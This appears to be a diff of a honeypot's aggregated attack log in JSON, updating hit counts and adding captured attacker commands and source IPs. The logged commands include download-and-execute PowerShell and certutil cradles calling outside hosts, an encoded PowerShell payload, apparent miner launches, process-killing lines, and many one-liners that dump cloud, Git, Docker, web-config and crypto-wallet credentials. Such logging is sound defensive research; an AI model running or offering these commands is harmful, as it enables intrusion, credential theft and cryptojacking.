@@ -6977,7 +6977,7 @@
     {
       "command": "certutil -urlcache -split -f http://211.37.175.23/sys/host.exe C:\\Users\\Public\\host.exe",
       "category": "download",
-      "times_seen": 693,
+      "times_seen": 763,
       "distinct_sources": 1,
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
@@ -6986,7 +6986,7 @@
     {
       "command": "del /q C:\\Users\\Public\\host.exe",
       "category": "other",
-      "times_seen": 693,
+      "times_seen": 763,
       "distinct_sources": 1,
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
@@ -6995,7 +6995,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 662,
+      "times_seen": 666,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -7004,7 +7004,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\cp.txt 2\u003enul",
       "category": "discovery",
-      "times_seen": 556,
+      "times_seen": 560,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -7013,7 +7013,7 @@
     {
       "command": "taskkill /F /IM powershell.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM pinetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM inetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM px.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM runtime-guard.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM PcaSvcdu6o.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM SyncHost.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM iis.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM mshta.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM wscript.exe \u003enul 2\u003e\u00261",
       "category": "execution",
-      "times_seen": 523,
+      "times_seen": 527,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -7022,7 +7022,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\sw.txt 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 490,
+      "times_seen": 494,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -7031,7 +7031,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_80 https://sync.showopenai.com \u003choneypot\u003e:80",
       "category": "download",
-      "times_seen": 266,
+      "times_seen": 270,
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-30",
@@ -7236,21 +7236,21 @@
       "answered_by": "canned"
     },
     {
+      "command": "del /q C:/ProgramData/wuauclt.tmp 2\u003eNUL \u0026 powershell -nop -c \"echo 1\" \u003e C:/ProgramData/wuauclt.tmp 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 167,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "(findstr /s /i \"connectionString Password PWD machineKey appSettings\" C:\\inetpub\\*.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 166,
       "distinct_sources": 2,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
-      "command": "del /q C:/ProgramData/wuauclt.tmp 2\u003eNUL \u0026 powershell -nop -c \"echo 1\" \u003e C:/ProgramData/wuauclt.tmp 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 166,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -7481,7 +7481,7 @@
     {
       "command": "exit",
       "category": "other",
-      "times_seen": 43,
+      "times_seen": 44,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -7499,7 +7499,7 @@
     {
       "command": "powershell -nop -w hidden -enc JABtAD0AMAA7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7AHQAcgB5AHsAJABhAD0AJABjAC4AQgBlAGcAaQBuAEMAbwBuAG4AZQBjAHQAKAAnADIALgAyADcALgAxADIALgA4ADYAJwAsADQANAAzACwAJABuAHUAbABsACwAJABuAHUAbABsACkAOwBpAGYAKAAkAGEALgBBAHMAeQBuAGMAVwBhAGkAdABIAGEAbgBkAGwAZQAuAFcAYQBpAHQATwBuAGUAKAAzADAAMAAwACkAKQB7ACQAbQA9ADEAfQB9AGMAYQB0AGMAaAB7AH0AOwAkAGMALgBDAGwAbwBzAGUAKAApADsAaQBmACgAJABtACAALQBlAHEAIAAwACkAewB0AHIAeQB7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7ACQAYQA9ACQAYwAuAEIAZQBnAGkAbgBDAG8AbgBuAGUAYwB0ACgAJwAyAC4AMgA3AC4AMQAyAC4AOAA2ACcALAA4ADAALAAkAG4AdQBsAGwALAAkAG4AdQBsAGwAKQA7AGkAZgAoACQAYQAuAEEAcwB5AG4AYwBXAGEAaQB0AEgAYQBuAGQAbABlAC4AVwBhAGkAdABPAG4AZQAoADMAMAAwADAAKQApAHsAJABtAD0AMQB9ADsAJABjAC4AQwBsAG8AcwBlACgAKQB9AGMAYQB0AGMAaAB7AH0AfQA7AGkAZgAoACQAbQAgAC0AZQBxACAAMAApAHsAdAByAHkAewAkAGMAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBTAG8AYwBrAGUAdABzAC4AVABjAHAAQwBsAGkAZQBuAHQAOwAkAGEAPQAkAGMALgBCAGUAZwBpAG4AQwBvAG4AbgBlAGMAdAAoACcAMgAuADIANwAuADEAMgAuADgANgAnACwAOAAwADkAMAAsACQAbgB1AGwAbAAsACQAbgB1AGwAbAApADsAaQBmACgAJABhAC4AQQBzAHkAbgBjAFcAYQBpAHQASABhAG4AZABsAGUALgBXAGEAaQB0AE8AbgBlACgAMwAwADAAMAApACkAewAkAG0A",
       "category": "other",
-      "times_seen": 38,
+      "times_seen": 39,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-30",
@@ -79749,6 +79749,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 11524 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 12036 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 2,
@@ -79908,6 +79917,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 9852 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -82242,6 +82260,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w57148.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w584db.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -82609,6 +82636,24 @@
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
       "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w7f66e.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w813a6.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w81520.cmd\"",
@@ -83004,6 +83049,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wb106d.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -89100,6 +89154,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w57148.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w584db.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 1,
@@ -89673,6 +89736,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w7f66e.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w813a6.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -90285,6 +90366,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\wb106d.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -106578,6 +106668,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo T648892\u003e C:/ProgramData/wuauclt.tmp",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo TEST123",
       "category": "other",
       "times_seen": 1,
@@ -119538,15 +119637,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "taskkill /F /PID 11524 \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
       "command": "taskkill /F /PID 11536 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -120012,6 +120102,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 4804 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -120852,6 +120951,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 7484 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 7488 /PID 9700 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -121641,15 +121749,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "answered_by": "canned"
-    },
-    {
-      "command": "taskkill /F /PID 9852 \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-29",
-      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -126351,6 +126450,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "whoami\u0026echo NXPOOL:4501bdfb\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\.git-credentials\" \"%u\\.netrc\" \"%u\\.npmrc\" \"%u\\.pypirc\" \"%u\\.s3cfg\" \"%u\\.dockercfg\" \"%u\\.docker\\config.json\" \"%u\\.kube\\config\" \"%u\\.aws\\credentials\" \"%u\\.aws\\config\" \"%u\\.config\\gcloud\\application_default_credentials.json\" \"%u\\.config\\gh\\hosts.yml\" \"%u\\.config\\doctl\\config.yaml\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "whoami\u0026echo NXPOOL:4606b6c6\u0026echo ===NX:ext-metamask=== \u0026 for /d %u in (C:\\Users\\*) do @dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\nkbihfbeogaeaoehlefnkodbefgpgknn\" 2\u003enul \u0026\u0026 echo [METAMASK-CHROME] %u \u0026 dir /b \"%u\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Local Extension Settings\\ejbalbakoplchlghecdalmeeeajnimhm\" 2\u003enul \u0026\u0026 echo [METAMASK-EDGE] %u",
       "category": "discovery",
       "times_seen": 1,
@@ -126415,6 +126523,15 @@
     },
     {
       "command": "whoami\u0026echo NXPOOL:514e03d6\u0026echo ===NX:ext-metamask=== \u0026 for /d %u in (C:\\Users\\*) do @dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\nkbihfbeogaeaoehlefnkodbefgpgknn\" 2\u003enul \u0026\u0026 echo [METAMASK-CHROME] %u \u0026 dir /b \"%u\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Local Extension Settings\\ejbalbakoplchlghecdalmeeeajnimhm\" 2\u003enul \u0026\u0026 echo [METAMASK-EDGE] %u",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:517baecd\u0026echo ===NX:process/environment=== \u0026 set",
       "category": "discovery",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -126576,6 +126693,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "whoami\u0026echo NXPOOL:69e56035\u0026for /f %i in ('docker ps -q 2^\u003enul') do @(echo ===NX:docker/%i=== \u0026 docker inspect --format \"{{range .Config.Env}}{{println .}}{{end}}\" %i 2\u003enul | findstr /i \"key token secret pass pwd credential auth private user host url dsn database db_ mysql postgres mongo redis amqp rabbit jdbc smtp mail aws azure gcp openai anthropic claude gemini kimi moonshot vercel api twilio stripe github gitlab slack discord supabase firebase cloudflare digitalocean shopify paypal telegram jwt session",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "whoami\u0026echo NXPOOL:6a2aa8b8\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\\.azure\" %f in (*.json *.config) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
       "category": "credential access",
       "times_seen": 1,
@@ -126703,6 +126829,15 @@
     },
     {
       "command": "whoami\u0026echo NXPOOL:79e267bc\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" \"%u\\.msmtprc\" \"%u\\.mailrc\" \"%u\\.git-credentials\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:79f216ac\u0026for /r \"%CD%\" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
       "category": "credential access",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -127278,6 +127413,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "whoami\u0026echo NXPOOL:c96b2b96\u0026for /r \"%CD%\" %f in (docker-compose.yml docker-compose.yaml appsettings.json application.yml application.properties config.json credentials.json) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "whoami\u0026echo NXPOOL:c96f481f\u0026echo ===NX:seeds=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\Desktop\\seed*\" \"%u\\Desktop\\mnemonic*\" \"%u\\Desktop\\recovery*\" \"%u\\Desktop\\backup*\" \"%u\\Desktop\\wallet*\" \"%u\\Documents\\seed*\" \"%u\\Documents\\mnemonic*\" \"%u\\Documents\\recovery*\" \"%u\\Documents\\wallet*backup*\" \"%u\\Downloads\\seed*\" \"%u\\Downloads\\mnemonic*\" 2\u003enul",
       "category": "discovery",
       "times_seen": 1,
@@ -127288,6 +127432,15 @@
     },
     {
       "command": "whoami\u0026echo NXPOOL:c9c1e03f\u0026echo ===NX:git-docker=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\.git-credentials\" 2\u003enul \u0026 type \"%u\\.npmrc\" 2\u003enul \u0026 type \"%u\\.docker\\config.json\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:c9e5dcc6\u0026for /r C:\\inetpub %f in (web.config appsettings.json application.yml application.properties settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
       "category": "credential access",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -127530,8 +127683,26 @@
       "answered_by": "canned"
     },
     {
+      "command": "whoami\u0026echo NXPOOL:e944dc40\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "whoami\u0026echo NXPOOL:e9645b18\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\\.azure\" %f in (*.json *.config) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
       "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:eb463598\u0026for /r \"%CD%\" %f in (settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
       "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-30",
@@ -127621,6 +127792,15 @@
     },
     {
       "command": "whoami\u0026echo NXPOOL:f384c6c3\u0026for /r \"%CD%\" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:f6a5e3b3\u0026for /r \"%CD%\" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
       "category": "credential access",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -134049,7 +134229,7 @@
       "ip": "102.180.5.218",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 5,
+      "requests": 9,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -134270,6 +134450,17 @@
       "source": "observed"
     },
     {
+      "ip": "103.169.174.7",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "103.17.154.218",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
@@ -134363,7 +134554,7 @@
       "ip": "103.211.110.10",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
-      "requests": 1559,
+      "requests": 1578,
       "kind": "exploit",
       "source": "observed"
     },
@@ -134521,6 +134712,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "103.52.147.126",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 23,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36"
       ],
       "source": "observed"
     },
@@ -135039,7 +135241,7 @@
       "ip": "114.143.160.148",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 37,
+      "requests": 38,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -135362,7 +135564,7 @@
       "ip": "122.252.227.242",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 1,
+      "requests": 2,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -135459,7 +135661,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 19671,
+      "requests": 19787,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -135485,6 +135687,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "129.159.52.54",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 87,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -135629,6 +135842,17 @@
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "136.0.251.197",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -135808,6 +136032,28 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "139.167.244.154",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "14.139.120.76",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -136060,7 +136306,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 54515,
+      "requests": 54697,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -136243,10 +136489,21 @@
       "source": "observed"
     },
     {
-      "ip": "150.129.158.39",
+      "ip": "150.129.107.32",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
       "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "150.129.158.39",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 10,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -136321,8 +136578,8 @@
     {
       "ip": "154.0.166.9",
       "first_seen": "2026-12-29",
-      "last_seen": "2026-12-29",
-      "requests": 68,
+      "last_seen": "2026-12-30",
+      "requests": 70,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36"
@@ -136651,6 +136908,17 @@
       "source": "observed"
     },
     {
+      "ip": "162.214.4.164",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
